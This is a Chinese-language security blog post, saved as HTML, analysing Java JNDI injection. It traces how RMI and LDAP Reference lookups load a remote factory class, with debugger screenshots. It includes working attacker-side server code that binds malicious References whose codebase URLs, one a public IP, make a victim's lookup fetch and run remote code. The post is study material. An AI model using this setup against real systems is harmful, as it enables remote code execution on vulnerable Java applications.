@@ -1,0 +1,404 @@
+<!DOCTYPE html>
+<html lang=ch>
+<head>
+    <!-- so meta -->
+    <meta charset="utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="HandheldFriendly" content="True">
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1" />
+    <meta name="description" content="JNDI描述JNDI(Java Naming and Directory Interface)，命名和目录接口。类似于一个索引中心，它允许客户端通过name发现和查找数据和对象  这里我们结合rmi来进行学习 jndi-rmi类似的，我们可以自定义一共jndi的服务端和客户端 服务端 1234567891011121314151617package jndi_test;import javax.n">
+<meta property="og:type" content="article">
+<meta property="og:title" content="JndI原理分析（补后续绕过）">
+<meta property="og:url" content="https://q1ng-li.github.io/2026/11/10/blog63/index.html">
+<meta property="og:site_name" content="q1ng">
+<meta property="og:description" content="JNDI描述JNDI(Java Naming and Directory Interface)，命名和目录接口。类似于一个索引中心，它允许客户端通过name发现和查找数据和对象  这里我们结合rmi来进行学习 jndi-rmi类似的，我们可以自定义一共jndi的服务端和客户端 服务端 1234567891011121314151617package jndi_test;import javax.n">
+<meta property="og:locale" content="ch_CN">
+<meta property="og:image" content="https://q1ng-li.github.io/images/r-139.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261110194305488.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261110194418819.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261110194719998.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261110204522639.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261110204634982.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261110211122244.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261110211710944.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261110211817142.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261110212233922.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261110212617573.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261110213012167.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261110213228868.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261110213357348.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261111151028157.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261111140700676.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261111151211245.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261111151543445.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261111201616229.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261111201932952.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261111202104840.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261111203041779.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261111204002841.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261111203743387.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261111204254948.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261111204541324.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261111204836322.png">
+<meta property="og:image" content="https://q1ng-li.github.io/images/image-20261111205459799.png">
+<meta property="article:published_time" content="2026-11-10T07:55:18.000Z">
+<meta property="article:modified_time" content="2026-11-11T13:00:15.440Z">
+<meta property="article:author" content="q1ng">
+<meta property="article:tag" content="java安全">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://q1ng-li.github.io/images/r-139.png">
+    
+    
+        
+          
+              <link rel="shortcut icon" href="/images/1.jpg">
+          
+        
+        
+          
+            <link rel="icon" type="image/png" href="/images/1.jpg" sizes="192x192">
+          
+        
+        
+          
+            <link rel="apple-touch-icon" sizes="180x180" href="/images/1.jpg">
+          
+        
+    
+    <!-- title -->
+    <title>JndI原理分析（补后续绕过）</title>
+    <!-- styles -->
+    
+<link rel="stylesheet" href="/lib/font-awesome/css/font-awesome.min.css">
+
+    
+<link rel="stylesheet" href="/lib/meslo-LG/styles.css">
+
+    
+<link rel="stylesheet" href="/lib/justified-gallery/justifiedGallery.min.css">
+
+    
+<link rel="stylesheet" href="/css/style.css">
+
+    <!-- rss -->
+    
+    
+    <!-- jquery -->
+    
+<script src="/lib/jquery/jquery.min.js"></script>
+
+<meta name="generator" content="Hexo 7.3.0"></head>
+
+<body>
+    <div class="banner">
+<div id="blogtitel" class="blogtitel">q1ng</div>
+<ul id="wrapper" class="wrapper">
+  <div class="sun">
+    <div class="star"></div>
+  </div>
+  <div class="mercury">
+    <div class="planet">
+      <div class="shadow"></div>
+    </div>
+  </div>
+  <div class="venus">
+    <div class="planet">
+      <div class="shadow"></div>
+    </div>
+  </div>
+  <div class="earth">
+    <div class="planet"><div class="shadow"></div></div>
+  </div>
+  <div class="mars">
+    <div class="planet"><div class="shadow"></div></div>
+  </div>
+  <div class="jupiter">
+    <div class="planet"><div class="shadow"></div></div>
+  </div>
+</ul>
+</div>
+
+    <div class="background">
+      
+        <div id="header-post">
+  <a id="menu-icon" href="#"><i class="fa fa-bars fa-lg"></i></a>
+  <a id="menu-icon-tablet" href="#"><i class="fa fa-bars fa-lg"></i></a>
+  <a id="top-icon-tablet" href="#" onclick="$('html, body').animate({ scrollTop: 0 }, 'fast');" style="display:none;"><i class="fa fa-chevron-up fa-lg"></i></a>
+  <span id="menu">
+    <span id="nav">
+      <ul>
+         
+          <li><a href="/home/">Home</a></li>
+         
+          <li><a href="/about/">About</a></li>
+         
+          <li><a href="/tags">Tags</a></li>
+         
+          <li><a href="/archives/">Writing</a></li>
+         
+          <li><a target="_blank" rel="noopener" href="http://github.com/tzvetkov75">Projects</a></li>
+        
+      </ul>
+    </span>
+    <br/>
+    <span id="actions">
+      <ul>
+        
+        <li><a class="icon" href="/2026/11/13/blog64/"><i class="fa fa-chevron-left" aria-hidden="true" onmouseover='$("#i-prev").toggle();' onmouseout='$("#i-prev").toggle();'></i></a></li>
+        
+        
+        <li><a class="icon" href="/2026/11/01/blog62/"><i class="fa fa-chevron-right" aria-hidden="true" onmouseover='$("#i-next").toggle();' onmouseout='$("#i-next").toggle();'></i></a></li>
+        
+        <li><a class="icon" href="#" onclick="$('html, body').animate({ scrollTop: 0 }, 'fast');"><i class="fa fa-chevron-up" aria-hidden="true" onmouseover='$("#i-top").toggle();' onmouseout='$("#i-top").toggle();'></i></a></li>
+        <li><a class="icon" href="#"><i class="fa fa-share-alt" aria-hidden="true" onmouseover='$("#i-share").toggle();' onmouseout='$("#i-share").toggle();' onclick='$("#share").toggle();return false;'></i></a></li>
+      </ul>
+      <span id="i-prev" class="info" style="display:none;">Previous post</span>
+      <span id="i-next" class="info" style="display:none;">Next post</span>
+      <span id="i-top" class="info" style="display:none;">Back to top</span>
+      <span id="i-share" class="info" style="display:none;">Share post</span>
+    </span>
+    <br/>
+    <div id="share" style="display: none">
+      <ul>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.facebook.com/sharer.php?u=https://q1ng-li.github.io/2026/11/10/blog63/"><i class="fa fa-facebook " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://twitter.com/share?url=https://q1ng-li.github.io/2026/11/10/blog63/&text=JndI原理分析（补后续绕过）"><i class="fa fa-twitter " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.linkedin.com/shareArticle?url=https://q1ng-li.github.io/2026/11/10/blog63/&title=JndI原理分析（补后续绕过）"><i class="fa fa-linkedin " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://pinterest.com/pin/create/bookmarklet/?url=https://q1ng-li.github.io/2026/11/10/blog63/&is_video=false&description=JndI原理分析（补后续绕过）"><i class="fa fa-pinterest " aria-hidden="true"></i></a></li>
+  <li><a class="icon" href="mailto:?subject=JndI原理分析（补后续绕过）&body=Check out this article: https://q1ng-li.github.io/2026/11/10/blog63/"><i class="fa fa-envelope " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://getpocket.com/save?url=https://q1ng-li.github.io/2026/11/10/blog63/&title=JndI原理分析（补后续绕过）"><i class="fa fa-get-pocket " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://reddit.com/submit?url=https://q1ng-li.github.io/2026/11/10/blog63/&title=JndI原理分析（补后续绕过）"><i class="fa fa-reddit " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.stumbleupon.com/submit?url=https://q1ng-li.github.io/2026/11/10/blog63/&title=JndI原理分析（补后续绕过）"><i class="fa fa-stumbleupon " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://digg.com/submit?url=https://q1ng-li.github.io/2026/11/10/blog63/&title=JndI原理分析（补后续绕过）"><i class="fa fa-digg " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.tumblr.com/share/link?url=https://q1ng-li.github.io/2026/11/10/blog63/&name=JndI原理分析（补后续绕过）&description="><i class="fa fa-tumblr " aria-hidden="true"></i></a></li>
+</ul>
+
+    </div>
+    <div id="toc">
+      <ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#JNDI%E6%8F%8F%E8%BF%B0"><span class="toc-number">1.</span> <span class="toc-text">JNDI描述</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#jndi-rmi"><span class="toc-number">1.1.</span> <span class="toc-text">jndi-rmi</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#jndi-Reference-rmi"><span class="toc-number">1.2.</span> <span class="toc-text">jndi Reference+rmi</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%B5%81%E7%A8%8B%E5%88%86%E6%9E%90"><span class="toc-number">1.2.0.1.</span> <span class="toc-text">流程分析</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#jndi-Reference-ldap"><span class="toc-number">1.3.</span> <span class="toc-text">jndi Reference+ldap</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%B5%81%E7%A8%8B%E5%88%86%E6%9E%90-1"><span class="toc-number">1.3.0.1.</span> <span class="toc-text">流程分析</span></a></li></ol></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%8F%82%E8%80%83"><span class="toc-number">2.</span> <span class="toc-text">参考</span></a></li></ol>
+    </div>
+  </span>
+</div>
+
+      
+      <div class="content index width mx-auto px2 my4">
+          
+          <article class="post" itemscope itemtype="http://schema.org/BlogPosting">
+  <header>
+    
+    <h1 class="posttitle" itemprop="name headline">
+        JndI原理分析（补后续绕过）
+    </h1>
+
+
+
+    <div class="meta">
+      <span class="author" itemprop="author" itemscope itemtype="http://schema.org/Person">
+        <span itemprop="name">q1ng</span>
+      </span>
+      
+    <div class="postdate">
+        <time datetime="2026-11-10T07:55:18.000Z" itemprop="datePublished">2026-11-10</time>
+    </div>
+
+
+      
+    <div class="article-tag">
+        <i class="fa fa-tag"></i>
+        <a class="tag-link-link" href="/tags/java%E5%AE%89%E5%85%A8/" rel="tag">java安全</a>
+    </div>
+
+
+    </div>
+  </header>
+  
+
+  <div class="content" itemprop="articleBody">
+    <h1 id="JNDI描述"><a href="#JNDI描述" class="headerlink" title="JNDI描述"></a>JNDI描述</h1><p>JNDI(Java Naming and Directory Interface)，命名和目录接口。类似于一个索引中心，它允许客户端通过name发现和查找数据和对象</p>
+<p><img src="/./../images/r-139.png" alt="img"></p>
+<p>这里我们结合rmi来进行学习</p>
+<h2 id="jndi-rmi"><a href="#jndi-rmi" class="headerlink" title="jndi-rmi"></a>jndi-rmi</h2><p>类似的，我们可以自定义一共jndi的服务端和客户端</p>
+<p>服务端</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package jndi_test;<br><br>import javax.naming.InitialContext;<br>import javax.naming.NamingException;<br>import java.rmi.RemoteException;<br>import java.rmi.registry.LocateRegistry;<br><br>public class jndiRmiServer &#123;<br>    public static void main(String[] args) throws NamingException, RemoteException &#123;<br><br>        LocateRegistry.createRegistry(1099);<br><br>        InitialContext initialContext = new InitialContext();<br>        initialContext.rebind(&quot;rmi://127.0.0.1:1099/jndi_rmi&quot;, new rmiObjectImpl());<br>        System.out.println(&quot;bound: rmi://127.0.0.1:1099/jndi_rmi&quot;);<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>客户端</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package jndi_test;<br><br>import javax.naming.InitialContext;<br>import javax.naming.NamingException;<br>import java.rmi.RemoteException;<br><br>public class jndiRmiClient &#123;<br>    public static void main(String[] args) throws NamingException, RemoteException &#123;<br>        InitialContext initialContext = new InitialContext();<br>        rmiObject ro = (rmiObject) initialContext.lookup(&quot;rmi://127.0.0.1:1099/jndi_rmi&quot;);<br>        System.out.println(ro.hello(&quot;q1ng&quot;));<br><br>    &#125;<br><br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>同样需要实现远程对象，与rmi一致，这里就不多赘述了</p>
+<p>实际上jndi_rmi底层还是依赖原生的rmi；我们在客户端下个断点作个验证</p>
+<p><img src="/./../images/image-20261110194305488.png" alt="image-20261110194305488"></p>
+<p>首先跟进这个lookup，进入到initialContext</p>
+<p><img src="/./../images/image-20261110194418819.png" alt="image-20261110194418819"></p>
+<p>最后跟进RegistryContext</p>
+<p><img src="/./../images/image-20261110194719998.png" alt="image-20261110194719998"></p>
+<p>这里的RegistryImpl_stub应该很熟悉了。因此，基于攻击rmi的方法也可以运用在这</p>
+<h2 id="jndi-Reference-rmi"><a href="#jndi-Reference-rmi" class="headerlink" title="jndi Reference+rmi"></a>jndi Reference+rmi</h2><p>这里仅仅是调用了Reference类</p>
+<p>实例化Reference类需要三个参数，className(绝对地址)，factory，factoryLocation,其中这里的jndi_test.TestRef是恶意的class代码(jdk8_121前)</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package jndi_test;<br><br>import javax.naming.InitialContext;<br>import javax.naming.NamingException;<br>import javax.naming.Reference;<br>import java.rmi.RemoteException;<br>import java.rmi.registry.LocateRegistry;<br><br>public class jndiRmiServer &#123;<br>    public static void main(String[] args) throws NamingException, RemoteException &#123;<br><br>        LocateRegistry.createRegistry(1099);<br><br>        InitialContext initialContext = new InitialContext();<br>//        initialContext.rebind(&quot;rmi://127.0.0.1:1099/jndi_rmi&quot;, new rmiObjectImpl());<br>        Reference refObj = new Reference(&quot;jndi_test.TestRef&quot;,&quot;jndi_test.TestRef&quot;,&quot;http://127.0.0.1:7777/&quot;);<br>        initialContext.rebind(&quot;rmi://127.0.0.1:1099/evilObj&quot;,refObj);<br><br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>接着开启http服务</p>
+<p><img src="/./../images/image-20261110204522639.png" alt="image-20261110204522639"></p>
+<p>再利用客户端进行lookup，即便报错，但仍然成功执行了代码</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package jndi_test;<br><br>import javax.naming.InitialContext;<br>import javax.naming.NamingException;<br>import java.rmi.RemoteException;<br><br>public class jndiRmiClient &#123;<br>    public static void main(String[] args) throws NamingException, RemoteException &#123;<br>        InitialContext initialContext = new InitialContext();<br>        rmiObject obj = (rmiObject) initialContext.lookup(&quot;rmi://127.0.0.1:1099/evilObj&quot;);<br>        System.out.println(obj.hello(&quot;q1ng&quot;));<br><br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p><img src="/./../images/image-20261110204634982.png" alt="image-20261110204634982"></p>
+<p>只要有可控的lookup,便可以绑定我们的恶意服务</p>
+<h4 id="流程分析"><a href="#流程分析" class="headerlink" title="流程分析"></a>流程分析</h4><p>依旧在lookup处断点，一直跟进到RegistryContext#lookup,这里便是之前跟进的原生rmi </p>
+<p><img src="/./../images/image-20261110211122244.png" alt="image-20261110211122244"></p>
+<p>这里是Registry_stub，接下来查询远程对象的存根。可以看到这里是ReferenceWrapper_Stub；这与我们之前绑定的Reference对象不一致，原因在于rebind中的逻辑</p>
+<p>一直跟到原生的Registry_stub</p>
+<p><img src="/./../images/image-20261110211710944.png" alt="image-20261110211710944"></p>
+<p>这里有一个encodeObject方法，跟进；这里的逻辑就很清晰了，判断obj的类型，返回不同的obj</p>
+<p><img src="/./../images/image-20261110211817142.png" alt="image-20261110211817142"></p>
+<p>回到RegistryContext#lookup，对称地，这里调用了decodeObject</p>
+<p><img src="/./../images/image-20261110212233922.png" alt="image-20261110212233922"></p>
+<p>跟进，这里判断获取；</p>
+<p><img src="/./../images/image-20261110212617573.png" alt="image-20261110212617573"></p>
+<p>然后调用NamingManager.getObjectInstance,我们跟进。这里留意一个信息，目前位置并没有弹出计算器，说明类的初始化并不是在rmi这个容器里面触发的，说明与容器context无关</p>
+<p>这里是从引用对象中获取Factory</p>
+<p><img src="/./../images/image-20261110213012167.png" alt="image-20261110213012167"></p>
+<p>我们跟进，这里进行类加载</p>
+<p><img src="/./../images/image-20261110213228868.png" alt="image-20261110213228868"></p>
+<p>我们跟进这个loadClass中，这里是本地加载jndi_test.TestRef类，并初始化（原因是我们之前调用过。这个类已经在本地存在缓存，因此这里直接触发初始化）</p>
+<p><img src="/./../images/image-20261110213357348.png" alt="image-20261110213357348"></p>
+<p>利用服务器加载</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package jndi_test;<br><br>import javax.naming.InitialContext;<br>import javax.naming.NamingException;<br>import javax.naming.Reference;<br>import java.rmi.RemoteException;<br>import java.rmi.registry.LocateRegistry;<br><br>public class jndiRmiServer &#123;<br>    public static void main(String[] args) throws NamingException, RemoteException &#123;<br><br>        LocateRegistry.createRegistry(1099);<br><br>        InitialContext initialContext = new InitialContext();<br>//        initialContext.rebind(&quot;rmi://127.0.0.1:1099/jndi_rmi&quot;, new rmiObjectImpl());<br>        Reference refObj = new Reference(&quot;EvilRef&quot;, &quot;EvilRef&quot;, &quot;http://103.218.242.206:7777/&quot;);<br>        initialContext.rebind(&quot;rmi://127.0.0.1:1099/evilObj&quot;,refObj);<br><br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>接上一步，这里的AppClassLoader无法获取该类；这里拿到了codebase,也就是我们的远程url</p>
+<p><img src="/./../images/image-20261111151028157.png" alt="image-20261111151028157"></p>
+<p>我们跟进，这里获取了类加载器FactoryURLClassLoader</p>
+<p><img src="/./../images/image-20261111140700676.png" alt="image-20261111140700676"></p>
+<p>接着调用loadClass进行类加载初始化</p>
+<p><img src="/./../images/image-20261111151211245.png" alt="image-20261111151211245"></p>
+<p>这里成功进行初始化。接下来getObjectInstance 进行实例化，弹出计算器</p>
+<p><img src="/./../images/image-20261111151543445.png" alt="image-20261111151543445"></p>
+<h2 id="jndi-Reference-ldap"><a href="#jndi-Reference-ldap" class="headerlink" title="jndi Reference+ldap"></a>jndi Reference+ldap</h2><p>这里有个新的名词，LDAP是轻量目录访问协议(LightweightDirectory Access Protocol)，是一种轻型目录访问协议，主要用于目录中资源的搜索和查询</p>
+<p>让ai起了一个ldap的server</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package jndi_Refer_ldap;<br><br>import javax.naming.InitialContext;<br>import javax.naming.NamingException;<br>import com.unboundid.ldap.listener.*;<br>import com.unboundid.ldap.sdk.LDAPException;<br>import com.unboundid.ldif.LDIFException;<br><br>import javax.naming.Reference;<br><br>public class ldapServer &#123;<br>    public ldapServer() throws NamingException &#123;<br>    &#125;<br><br>    public static void main(String[] args) throws NamingException, LDAPException, LDIFException, InterruptedException &#123;<br>        /**<br>         * 启动Ldap服务<br>         */<br><br>            InMemoryDirectoryServerConfig cfg =<br>                    new InMemoryDirectoryServerConfig(&quot;dc=example,dc=com&quot;);<br>            cfg.setSchema(null);<br>            cfg.setListenerConfigs(InMemoryListenerConfig.createLDAPConfig(&quot;ldap&quot;, 10389));<br><br>            InMemoryDirectoryServer ds = new InMemoryDirectoryServer(cfg);<br><br>            ds.add(&quot;dn: dc=example,dc=com&quot;,&quot;objectClass: top&quot;, &quot;objectClass: domain&quot;, &quot;dc: example&quot;);<br><br>            ds.add(&quot;dn: cn=test,dc=example,dc=com&quot;,<br>                    &quot;objectClass: top&quot;,<br>                    &quot;objectClass: javaNamingReference&quot;,<br>                    &quot;cn: test&quot;,<br>                    &quot;javaClassName: EvilRef&quot;,<br>                    &quot;javaFactory: EvilRef&quot;,<br>                    &quot;javaCodebase: http://127.0.0.1:7777/&quot;);<br><br>            ds.startListening();<br><br>        InitialContext ctx = new InitialContext();<br>        ctx.rebind(&quot;ldap://127.0.0.1:10389/cn=test,dc=example,dc=com&quot;,<br>                new Reference(&quot;EvilRef&quot;, &quot;EvilRef&quot;, &quot;http://127.0.0.1:7777/&quot;));<br>            <br>            <br>        <br>            System.out.println(&quot;LDAP listening on 10389&quot;);<br>            Thread.sleep(Long.MAX_VALUE);<br><br><br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+
+
+<p>而客户端</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><code class="hljs plaintext">package jndi_Refer_ldap;<br><br>import javax.naming.InitialContext;<br>import javax.naming.NamingException;<br><br>public class ldapClient &#123;<br>    public static void main(String[] args) throws NamingException &#123;<br><br>        InitialContext initialContext = new InitialContext();<br>        initialContext.lookup(&quot;ldap://127.0.0.1:10389/cn=test,dc=example,dc=com&quot;);<br>    &#125;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>这么看和rmi还是很相似的，我们也分析下流程</p>
+<h4 id="流程分析-1"><a href="#流程分析-1" class="headerlink" title="流程分析"></a>流程分析</h4><p>同样的，我们在lookup处断点</p>
+<p>通过<code>getURLOrDefaultInitCtx</code>方法通过判断协议来确定接下来处理的上下文</p>
+<p><img src="/./../images/image-20261111201616229.png" alt="image-20261111201616229"></p>
+<p>这里当然是ldapURLContext</p>
+<p><img src="/./../images/image-20261111201932952.png" alt="image-20261111201932952"></p>
+<p>调用<code>getRootURLContext</code>方法分割解析路径获取解析结果，在调用<code>getResolvedObj</code>方法获取解析结果对象<code>LdapCtx</code> </p>
+<p><img src="/./../images/image-20261111202104840.png" alt="image-20261111202104840"></p>
+<p>接着调用ctsx的lookup(这里会跟进父类的PartialCompositeContext)，这里直接看Ldap#c_lookup</p>
+<p><img src="/./../images/image-20261111203041779.png" alt="image-20261111203041779"></p>
+<p>看到这里的decode很熟悉，我们跟进看看；这里按照不同的数据类型走进不同的分支</p>
+<p><img src="/./../images/image-20261111204002841.png" alt="image-20261111204002841"></p>
+<p><img src="/./../images/image-20261111203743387.png" alt="image-20261111203743387"></p>
+<p>接下来调用decodeReference方法</p>
+<p><img src="/./../images/image-20261111204254948.png" alt="image-20261111204254948"></p>
+<p>这里相当于将引用对象解密，返回obj;回到Ldap#c_lookup</p>
+<p><img src="/./../images/image-20261111204541324.png" alt="image-20261111204541324"></p>
+<p>接下来类似的，调用DirectoryManager.getObjectInstance，里面是对这个对象初始化实例化</p>
+<p><img src="/./../images/image-20261111204836322.png" alt="image-20261111204836322"></p>
+<p>走到这又很熟悉了，进入getObjectFactoryFromReference</p>
+<p>后面和rmi后续一样，一开始调用appClassLoader在本地无法查询该类，然后实例化了URLClassLoader，最后成功远程加载初始化</p>
+<p>接着调用factory.getObjectInstance,进行实例化</p>
+<p><img src="/./../images/image-20261111205459799.png" alt="image-20261111205459799"></p>
+<h1 id="参考"><a href="#参考" class="headerlink" title="参考"></a>参考</h1><p><a target="_blank" rel="noopener" href="https://www.bilibili.com/video/BV1L3411a7ax/">https://www.bilibili.com/video/BV1L3411a7ax/</a></p>
+<p><a target="_blank" rel="noopener" href="https://okaytc.github.io/posts/ad3be040.html">https://okaytc.github.io/posts/ad3be040.html</a></p>
+
+  </div>
+</article>
+
+
+
+      </div>
+      
+       <div id="footer-post-container">
+  <div id="footer-post">
+
+    <div id="nav-footer" style="display: none">
+      <ul>
+         
+          <li><a href="/home/">Home</a></li>
+         
+          <li><a href="/about/">About</a></li>
+         
+          <li><a href="/tags">Tags</a></li>
+         
+          <li><a href="/archives/">Writing</a></li>
+         
+          <li><a target="_blank" rel="noopener" href="http://github.com/tzvetkov75">Projects</a></li>
+        
+      </ul>
+    </div>
+
+    <div id="toc-footer" style="display: none">
+      <ol class="toc"><li class="toc-item toc-level-1"><a class="toc-link" href="#JNDI%E6%8F%8F%E8%BF%B0"><span class="toc-number">1.</span> <span class="toc-text">JNDI描述</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#jndi-rmi"><span class="toc-number">1.1.</span> <span class="toc-text">jndi-rmi</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#jndi-Reference-rmi"><span class="toc-number">1.2.</span> <span class="toc-text">jndi Reference+rmi</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%B5%81%E7%A8%8B%E5%88%86%E6%9E%90"><span class="toc-number">1.2.0.1.</span> <span class="toc-text">流程分析</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#jndi-Reference-ldap"><span class="toc-number">1.3.</span> <span class="toc-text">jndi Reference+ldap</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%B5%81%E7%A8%8B%E5%88%86%E6%9E%90-1"><span class="toc-number">1.3.0.1.</span> <span class="toc-text">流程分析</span></a></li></ol></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%8F%82%E8%80%83"><span class="toc-number">2.</span> <span class="toc-text">参考</span></a></li></ol>
+    </div>
+
+    <div id="share-footer" style="display: none">
+      <ul>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.facebook.com/sharer.php?u=https://q1ng-li.github.io/2026/11/10/blog63/"><i class="fa fa-facebook fa-lg" aria-hidden="true"></i></a></li>
